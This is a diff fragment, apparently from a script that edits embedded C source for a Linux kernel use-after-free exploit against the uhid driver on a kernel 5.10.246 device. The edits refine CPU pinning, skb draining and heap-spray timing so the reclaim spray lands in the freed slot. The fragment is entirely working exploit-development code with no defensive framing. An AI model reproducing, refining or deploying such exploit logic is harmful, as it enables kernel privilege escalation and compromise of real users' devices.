@@ -3408,11 +3408,15 @@ static int pin_cpu_preferred(int pref, const cpu_set_t *allowed,
         if (pin_cpu_preferred(cpu, &saved_aff, "uaf") < 0)
             goto out;
     }
-    /* Drain previous skbs after pinning, so previous frees, the target
-     * free, the reclaim writes and the trigger all sit on one verified
-     * CPU (same free->reclaim ordering, stronger locality). */
+    /* Drain previous skbs while pinned, free the target on the verified
+     * CPU, then restore the caller's mask before spraying: spray_fire()
+     * distributes allocations over CPUs in the current affinity mask, so
+     * leaving the single-CPU pin active would confine the reclaim spray
+     * to one CPU and could miss the freed slot. */
     spray_drain();
-    uhid_destroy(fd_t);""",
+    uhid_destroy(fd_t);
+    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
+    pinned = 0;""",
     ))
 
     _timing_edits.append((
@@ -3421,9 +3425,7 @@ static int pin_cpu_preferred(int pref, const cpu_set_t *allowed,
     pinned = 0;
     usleep(150000);
     rc = 0;""",
-        r"""    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
-    pinned = 0;
-    /* diting 5.10.246 uhid_char_write calls hid_input_report()
+        r"""    /* diting 5.10.246 uhid_char_write calls hid_input_report()
      * synchronously (vmlinux disassembly), so the vals[] store has landed
      * before write() returns.  Keep one short sesame-style guard instead
      * of the old fixed 150 ms sleep before teardown. */
